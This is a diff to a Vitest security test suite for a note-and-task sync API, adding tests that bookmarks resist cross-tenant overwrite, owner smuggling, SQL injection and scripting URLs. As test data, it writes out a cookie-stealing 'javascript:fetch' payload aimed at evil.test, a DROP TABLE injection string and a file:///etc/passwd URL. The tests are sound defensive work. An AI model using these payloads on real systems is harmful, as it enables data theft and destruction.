@@ -2,7 +2,7 @@ import { beforeEach, describe, expect, it } from 'vitest'
 import { SignJWT, UnsecuredJWT } from 'jose'
 import { createVerifier } from './auth'
 import { handleApi } from './handler'
-import { createKeys, createTestDb, note, PROJECT, task } from './test-utils'
+import { bookmark, createKeys, createTestDb, note, PROJECT, task } from './test-utils'
 import type { PullResponse, PushResponse } from '../src/services/sync/protocol'
 
 /**
@@ -77,7 +77,7 @@ describe('cross tenant access', () => {
     expect(attack.tasks[0]).toMatchObject({ status: 'rejected', reason: 'forbidden' })
 
     expect({ n: await row('notes', 'n1'), f: await row('folders', 'f1'), t: await row('tasks', 't1') }).toEqual(before)
-    expect(await pull(b)).toMatchObject({ notes: [], folders: [], tasks: [], vault_items: [], vault_key: null })
+    expect(await pull(b)).toMatchObject({ notes: [], folders: [], tasks: [], bookmarks: [], vault_items: [], vault_key: null })
   })
 
   it('B pointing a note at A\'s folder id never exposes A\'s folder', async () => {
@@ -163,3 +163,44 @@ describe('injection and abuse', () => {
     expect(res.headers.get('access-control-allow-origin')).toBeNull()
   })
 })
+
+describe('bookmarks', () => {
+  it('B cannot overwrite, delete or read A\'s bookmark, and the row stays byte for byte unchanged', async () => {
+    const a = await keys.sign({ sub: 'user-a' })
+    const b = await keys.sign({ sub: 'user-b' })
+    await push(a, { bookmarks: [{ record: bookmark({ id: 'bm1', title: 'A private link', note: 'secret reason' }), fields: {} }] })
+    const before = await row('bookmarks', 'bm1')
+    const attack = await push(b, {
+      bookmarks: [{ record: bookmark({ id: 'bm1', title: 'HACKED', url: 'https://evil.test/' }), fields: { title: 'HACKED', url: 'https://evil.test/', deleted_at: '2030-01-01T00:00:00.000Z' } }],
+    })
+    expect(attack.bookmarks[0]).toMatchObject({ status: 'rejected', reason: 'forbidden' })
+    expect(await row('bookmarks', 'bm1')).toEqual(before)
+    expect((await pull(b)).bookmarks).toEqual([])
+    expect((await pull(a)).bookmarks[0]).toMatchObject({ title: 'A private link', note: 'secret reason' })
+  })
+
+  it('cannot claim a bookmark for another user by smuggling an owner', async () => {
+    const b = await keys.sign({ sub: 'user-b' })
+    const res = await push(b, { bookmarks: [{ record: { ...bookmark({ id: 'bm2' }), owner_id: 'user-a' }, fields: {} }] })
+    expect(res.bookmarks[0]).toMatchObject({ status: 'rejected', reason: 'invalid' })
+    expect(await row('bookmarks', 'bm2')).toBeNull()
+  })
+
+  it('stores a hostile looking title as plain text, never as SQL', async () => {
+    const a = await keys.sign({ sub: 'user-a' })
+    const title = "x'); DROP TABLE bookmarks;--"
+    await push(a, { bookmarks: [{ record: bookmark({ id: 'bm3', title }), fields: {} }] })
+    expect((await row('bookmarks', 'bm3'))?.title).toBe(title)
+    expect((await pull(a)).bookmarks).toHaveLength(1)
+  })
+
+  it('refuses scripting addresses even when the request is signed in and well formed', async () => {
+    const a = await keys.sign({ sub: 'user-a' })
+    for (const url of ['javascript:fetch("//evil.test?c="+document.cookie)', 'data:text/html;base64,PHNjcmlwdD4=', 'file:///etc/passwd']) {
+      const res = await push(a, { bookmarks: [{ record: bookmark({ id: 'bm4', url }), fields: {} }] })
+      expect(res.bookmarks[0]).toMatchObject({ status: 'rejected' })
+    }
+    expect(await row('bookmarks', 'bm4')).toBeNull()
+  })
+})
+
